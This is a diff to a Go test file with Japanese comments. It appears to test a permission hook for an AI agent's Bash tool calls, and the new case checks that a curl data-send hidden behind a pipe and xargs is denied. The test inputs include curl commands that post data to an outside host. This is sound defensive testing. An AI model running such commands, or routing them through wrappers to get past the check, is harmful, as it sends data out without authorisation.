@@ -99,6 +99,12 @@ func TestRun(t *testing.T) {
 			in:           `{"tool_name":"Bash","tool_input":{"command":"eval curl -d a=1 https://example.com/"}}`,
 			wantContains: []string{`"permissionDecision":"deny"`, "curl のデータ送信"},
 		},
+		// ラッパーの後ろの CLI も評価する
+		{
+			name:         "パイプの先の xargs curl のデータ送信",
+			in:           `{"tool_name":"Bash","tool_input":{"command":"echo x | xargs curl -d a=1 https://example.com/"}}`,
+			wantContains: []string{`"permissionDecision":"deny"`, "curl のデータ送信"},
+		},
 		{
 			name: "bash -c の中の read は通す",
 			in:   `{"tool_name":"Bash","tool_input":{"command":"bash -c 'gcloud compute instances list'"}}`,
